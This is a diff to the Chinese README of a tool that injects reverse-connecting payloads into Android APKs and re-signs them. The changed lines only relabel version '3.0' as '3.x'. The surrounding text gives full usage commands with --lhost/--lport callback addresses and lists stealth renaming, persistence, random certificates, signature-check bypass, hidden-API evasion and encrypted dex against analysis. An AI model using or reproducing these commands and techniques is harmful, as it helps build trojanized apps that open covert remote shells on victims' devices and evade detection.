@@ -23,7 +23,7 @@
 |---|---|---|
 | 能装的 Android | 到 Android 10 左右（`resources.arsc` 压缩、`.so` 4KB 页对齐 → 新系统直接装不上） | **Android 11 ~ 16 可安装**（arsc STORE + 4 字节对齐、`.so` 16KB 页对齐、targetSdk 自动抬高、v1/v2/v3 签名）；Android 15 实测装机启动 |
 | 能跑的 Android | 装上后大概率闪退（壳里 6 处判断写反、`addDexFiles` 永远空表） | **Android 13 / 15 真机逐模式实测**（payload 真的连上 handler），见兼容矩阵 |
-| 宿主 dex | 用 baksmali→smali 往返后重编译，遇到 ktor 等库会 `IncompatibleClassChangeError` | **一个字节都不动**（模式 2/4/5/6）；模式 1/3 默认明文搬成 `classesN.dex`（3.0，任何版本都成立），要加密时显式 `--encrypt-dex` |
+| 宿主 dex | 用 baksmali→smali 往返后重编译，遇到 ktor 等库会 `IncompatibleClassChangeError` | **一个字节都不动**（模式 2/4/5/6）；模式 1/3 默认明文搬成 `classesN.dex`（3.x 默认，任何版本都成立），要加密时显式 `--encrypt-dex` |
 | 加密 dex 放哪 | 加密后仍叫 `classesN.dex` 放根目录 → ART 打开 APK 就失败 | 放进 `assets/apkhook/dex/*.bin`，运行时解出来（仅 `--encrypt-dex`，且只有 Android 9 及以下能可靠载入） |
 | 大小写重名条目 | Windows/macOS 解包会互相覆盖，重打包丢 300+ 条目 → 资源错乱闪退 | `_apkhook_dup/` 隔离 + `namemap.json` 还原文件名，逐条 CRC 校验 0 差异 |
 | 注入代码 | 生成的 smali 带字面 `{p0}`、插在 `.locals` 之前 → 汇编必失败 | 注入点自动选 Application/launcher Activity，指令插在 `.locals` 之后，payload 独立 dex 避免 64K 超限 |
@@ -119,19 +119,19 @@ python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 --dry-run
 python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 \
   --rename-package com.new.pkg --label "新名字" --jobs 4 --log run.log
 
-# 3.0：全套硬活一起上（隐身 + 全保活 + 随机证书 + 签名绕过 + 拆分包）
+# 3.x：全套硬活一起上（隐身 + 全保活 + 随机证书 + 签名绕过 + 拆分包）
 python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 \
   --stealth --keepalive full --cert-profile random --seed mybuild \
   --sig-bypass --split abi
 
-# 3.0：批量 + 机器可读
+# 3.x：批量 + 机器可读
 python main.py --batch ./apks -m 6 --lhost 192.0.2.10 --lport 4444
 python main.py -n app.apk -m 6 --lhost 192.0.2.10 --lport 4444 --json
 
-# 3.0：装上之后自检（装包→启动→抓 logcat→给结论）
+# 3.x：装上之后自检（装包→启动→抓 logcat→给结论）
 python main.py --doctor -n WorkDir/AllFinish.apk --device <serial>
 
-# 3.0：可选图形界面（没装 PySide6 只提示一句，不影响命令行）
+# 3.x：可选图形界面（没装 PySide6 只提示一句，不影响命令行）
 python main.py --gui
 ```
 
@@ -197,7 +197,7 @@ report.json 里写 payload_encrypted_fallback: true
 
 想让低版本机器也走内存加载：用 `--min-sdk 26` 把清单 minSdk 抬上去。
 
-3.0 起壳不再只有一条隐藏 API 路径，而是逐级降级（任何一级失败都继续下一级，不抛异常）：
+3.x 起壳不再只有一条隐藏 API 路径，而是逐级降级（任何一级失败都继续下一级，不抛异常）：
 
 | 级别 | 触发条件 | 做法 |
 |---|---|---|
@@ -208,7 +208,7 @@ report.json 里写 payload_encrypted_fallback: true
 
 `--hiddenapi auto`（默认）走全阶梯，`unsafe`/`inmemory` 只留对应档，`off` 则完全不做豁免。
 
-3.0 起模式 1/3 **默认把宿主 dex 明文放进 `classesN.dex`**（Android 10+ 起 `DexPathList`/`LoadedApk`
+3.x 起模式 1/3 **默认把宿主 dex 明文放进 `classesN.dex`**（Android 10+ 起 `DexPathList`/`LoadedApk`
 全是 deny 的隐藏 API，运行时"塞回去"这条路本质上靠不住），壳只负责换 `Application` 和注入 payload，
 所以 `--hiddenapi off` 配 `-m 1/3` 也能跑；只有显式加了 `--encrypt-dex`（要静态防分析时才用，
 仅 Android 9 及以下可靠）壳才必须自己解密塞回 ClassLoader，这时 `--hiddenapi off` 会**直接拒跑**。
@@ -243,13 +243,13 @@ report.json 里写 payload_encrypted_fallback: true
 | `--strict-compat` | 兼容问题直接报错，不自动降级 |
 | `--no-payload-start` | 排障：只装注入探针，不启动 payload |
 | `--mode-help` / `--about` | 打印模式说明 / 版本与归属 |
-| `--hiddenapi {auto,direct,unsafe,inmemory,off}` | 隐藏 API 阶梯（3.0，默认 `auto`）；`off` 仅在 `--encrypt-dex` 的 `-m 1/3` 下会拒跑 |
+| `--hiddenapi {auto,direct,unsafe,inmemory,off}` | 隐藏 API 阶梯（3.x，默认 `auto`）；`off` 仅在 `--encrypt-dex` 的 `-m 1/3` 下会拒跑 |
 | `--encrypt-dex` | 模式 1/3 把宿主 dex 加密进 `assets/<assets>/dex/*.bin`（2.x 默认行为，Android 10+ 需隐藏 API 才载得进来，仅 Android 9 及以下可靠） |
-| `--keepalive {service,full,none}` | 保活强度（3.0，默认 `service` = 2.x 行为）；`full` 用 `-m 1` 或 `-m 6` 跑 |
+| `--keepalive {service,full,none}` | 保活强度（3.x，默认 `service` = 2.x 行为）；`full` 用 `-m 1` 或 `-m 6` 跑 |
 | `--stealth` | 随机入口类/assets 目录/日志名/tag，去 debuggable、通知用宿主 App 名 |
 | `--sig-bypass` | 扫宿主签名校验点 + 注入运行时改写（放在 `super.onCreate()` 之前） |
 | `--no-scan` | 不扫描签名校验点（`--sig-bypass` 仍会扫，因为它需要原指纹） |
-| `--cert-profile {legacy,random,play,self}` | 签名证书（3.0，默认 `legacy`）；`random` 配 `--seed` 可复现 |
+| `--cert-profile {legacy,random,play,self}` | 签名证书（3.x，默认 `legacy`）；`random` 配 `--seed` 可复现 |
 | `--legacy-keystore` | `--cert-profile legacy` 的别名 |
 | `--split {abi,density}` / `--abi` / `--density` | 额外输出拆分包 + `install-multiple` 脚本；宿主是整包时改成按 `lib/<abi>/` 出多个自洽变体（各自签名，普通 `adb install` 即可） |
 | `--lhost2 / --lport2` | 第二段 handler（双回连地址） |
